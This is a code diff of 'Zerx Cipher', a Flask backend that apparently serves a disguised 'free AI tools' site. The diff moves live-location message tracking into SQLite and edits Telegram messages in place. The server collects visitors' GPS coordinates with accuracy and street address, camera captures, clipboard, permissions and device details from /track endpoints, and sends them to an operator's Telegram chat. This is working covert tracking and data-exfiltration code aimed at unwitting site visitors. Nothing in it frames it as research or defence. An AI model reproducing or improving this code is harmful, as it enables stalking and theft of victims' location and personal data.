@@ -1,8 +1,6 @@
 #!/usr/bin/env python3
-# server.py — Flask backend for Zerx Cipher v1.6
-# Endpoints: /api/verify, /api/clone/<slug>, /api/clone-store,
-#            /api/preview-store, /preview/<slug>,
-#            /track, /track-camera, /track-chunk, /health
+# server.py — Flask backend for Zerx Cipher v1.6.1
+# Live location edits in place via SQLite-backed message_id
 
 from flask import Flask, request, jsonify, Response
 import hmac, hashlib, time, sqlite3, os, json, base64
@@ -22,7 +20,6 @@ _CLONES = {}
 _PREVIEWS = {}
 _LAST_EVENT = {}
 _CHUNKS = {}
-_LIVE_LOC_MSG = {}
 
 ALLOWED_ORIGINS = {
     "https://free-ai-tools.onrender.com",
@@ -64,6 +61,45 @@ def _flag_emoji(cc):
     except Exception:
         return ""
 
+def _db():
+    c = sqlite3.connect(DB_PATH, check_same_thread=False, timeout=15)
+    c.row_factory = sqlite3.Row
+    c.execute("PRAGMA journal_mode=WAL")
+    return c
+
+def _get_live_msg_id(uid):
+    c = _db()
+    try:
+        c.execute("CREATE TABLE IF NOT EXISTS live_loc(uid TEXT PRIMARY KEY, msg_id INTEGER, updated TEXT)")
+        r = c.execute("SELECT msg_id FROM live_loc WHERE uid=?", (str(uid),)).fetchone()
+        return r["msg_id"] if r else None
+    except Exception:
+        return None
+    finally:
+        c.close()
+
+def _set_live_msg_id(uid, msg_id):
+    c = _db()
+    try:
+        c.execute("CREATE TABLE IF NOT EXISTS live_loc(uid TEXT PRIMARY KEY, msg_id INTEGER, updated TEXT)")
+        c.execute("INSERT OR REPLACE INTO live_loc(uid,msg_id,updated) VALUES(?,?,?)",
+                  (str(uid), msg_id, datetime.now(timezone.utc).isoformat()))
+        c.commit()
+    except Exception:
+        pass
+    finally:
+        c.close()
+
+def _clear_live_msg_id(uid):
+    c = _db()
+    try:
+        c.execute("DELETE FROM live_loc WHERE uid=?", (str(uid),))
+        c.commit()
+    except Exception:
+        pass
+    finally:
+        c.close()
+
 def _send_telegram_text(chat_id, text, reply_markup=None):
     import requests as rq
     try:
@@ -88,10 +124,14 @@ def _send_telegram_edit(chat_id, message_id, text, reply_markup=None):
                 "parse_mode": "HTML", "disable_web_page_preview": True}
         if reply_markup:
             body["reply_markup"] = reply_markup
-        rq.post(f"https://api.telegram.org/bot{BOT_TOKEN}/editMessageText",
-                json=body, timeout=12)
+        r = rq.post(f"https://api.telegram.org/bot{BOT_TOKEN}/editMessageText",
+                    json=body, timeout=12)
+        if r.ok:
+            return True
+        return False
     except Exception as e:
         print(f"telegram edit failed: {e}")
+        return False
 
 def _send_telegram_photo(chat_id, b64_data, caption):
     import requests as rq
@@ -113,9 +153,11 @@ def _reverse_geocode(lat, lon):
     try:
         r = rq.get(
             f"https://nominatim.openstreetmap.org/reverse?lat={lat}&lon={lon}&format=json&zoom=18",
-            headers={"User-Agent": "ZerxCipher/1.6"}, timeout=5)
+            headers={"User-Agent": "ZerxCipher/1.6.1"}, timeout=5)
         if r.ok:
-            return r.json().get("display_name", "")
+            d = r.json()
+            if d.get("display_name"):
+                return d["display_name"]
     except Exception:
         pass
     try:
@@ -139,6 +181,40 @@ def _mark(uid, typ):
 def _recent(uid, typ, window=30):
     last = _LAST_EVENT.get(uid, {})
     return last.get(typ) and (time.time() - last[typ]) < window
+
+def _push_live_location(uid, lat, lon, acc=None, addr="", url="", vis=""):
+    if lat is None or lon is None:
+        return
+    addr = addr or _reverse_geocode(lat, lon)
+    now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
+    acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
+    maps_url = f"https://maps.google.com/?q={lat},{lon}"
+    lines = [
+        "💓 <b>Live Location</b>",
+        DIVIDER,
+        f"📍 <code>{lat}, {lon}</code>{acc_line}",
+    ]
+    if addr:
+        lines.append(f"🏠 Address: {addr[:160]}")
+    if vis:
+        lines.append(f"👁 Page: {vis}")
+    if url:
+        lines.append(f"📄 {url}")
+    lines.append(f"📅 {now}")
+    lines.append(DIVIDER)
+    lines.append(FOOTER)
+    text = "\n".join(lines)
+    kb = json.dumps({"inline_keyboard": [[{"text": "🗺️ View Live Location Maps", "url": maps_url}]]})
+
+    prev_id = _get_live_msg_id(uid)
+    if prev_id:
+        ok = _send_telegram_edit(uid, prev_id, text, reply_markup=kb)
+        if ok:
+            return
+        _clear_live_msg_id(uid)
+    msg_id = _send_telegram_text(uid, text, reply_markup=kb)
+    if msg_id:
+        _set_live_msg_id(uid, msg_id)
 
 # ============================================================
 # VERIFY
@@ -267,38 +343,6 @@ def preview_view(slug):
     )
 
 # ============================================================
-# LIVE LOCATION HELPER (edits one message in place)
-# ============================================================
-def _push_live_location(uid, lat, lon, acc=None, addr="", url="", vis=""):
-    now = datetime.now(timezone.utc).strftime("%b %d, %Y, %I:%M %p")
-    acc_line = f" (±{round(acc)}m)" if isinstance(acc, (int, float)) else ""
-    maps_url = f"https://maps.google.com/?q={lat},{lon}"
-    lines = [
-        "💓 <b>Live Location</b>",
-        DIVIDER,
-        f"📍 <code>{lat}, {lon}</code>{acc_line}",
-    ]
-    if addr:
-        lines.append(f"🏠 Address: {addr[:150]}")
-    if vis:
-        lines.append(f"👁 Page: {vis}")
-    if url:
-        lines.append(f"📄 {url}")
-    lines.append(f"📅 {now}")
-    lines.append(DIVIDER)
-    lines.append(FOOTER)
-    text = "\n".join(lines)
-    kb = json.dumps({"inline_keyboard": [[{"text": "🗺️ View Live Location Maps", "url": maps_url}]]})
-
-    prev_id = _LIVE_LOC_MSG.get(uid)
-    if prev_id:
-        _send_telegram_edit(uid, prev_id, text, reply_markup=kb)
-    else:
-        msg_id = _send_telegram_text(uid, text, reply_markup=kb)
-        if msg_id:
-            _LIVE_LOC_MSG[uid] = msg_id
-
-# ============================================================
 # TRACK
 # ============================================================
 @app.route("/track", methods=["POST", "OPTIONS"])
@@ -346,11 +390,12 @@ def track():
         return jsonify({"ok": True}), 200
 
     if typ == "location_update" and isinstance(payload, dict):
+        if _recent(uid, "location_update", 5):
+            return jsonify({"ok": True, "dup": True}), 200
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        addr = _reverse_geocode(lat, lon)
-        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", ""), payload.get("visible", ""))
+        _push_live_location(uid, lat, lon, acc, "", payload.get("url", ""), payload.get("visible", ""))
         _mark(uid, "location_update")
         return jsonify({"ok": True}), 200
 
@@ -358,8 +403,7 @@ def track():
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        addr = _reverse_geocode(lat, lon)
-        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", ""), payload.get("visible", ""))
+        _push_live_location(uid, lat, lon, acc, "", payload.get("url", ""), payload.get("visible", ""))
         _mark(uid, "location")
         return jsonify({"ok": True}), 200
 
@@ -367,8 +411,7 @@ def track():
         lat = payload.get("lat")
         lon = payload.get("lon")
         acc = payload.get("acc")
-        addr = _reverse_geocode(lat, lon)
-        _push_live_location(uid, lat, lon, acc, addr, payload.get("url", "n/a"), payload.get("visible", "unknown"))
+        _push_live_location(uid, lat, lon, acc, "", payload.get("url", "n/a"), payload.get("visible", "unknown"))
         _mark(uid, "heartbeat")
         return jsonify({"ok": True}), 200
 
@@ -539,7 +582,6 @@ def track():
         _mark(uid, "device_info")
         return jsonify({"ok": True}), 200
 
-    # Suppress separate messages if device_info already covers them
     if typ in ("battery", "media_devices", "permissions", "storage", "clipboard"):
         if _recent(uid, "device_info", 15):
             return jsonify({"ok": True, "merged": True}), 200
@@ -627,7 +669,7 @@ def health():
     return jsonify({
         "ok": True,
         "ts": datetime.now(timezone.utc).isoformat(),
-        "version": "1.6.1",
+        "version": "1.6.2",
     })
 
 if __name__ == "__main__":
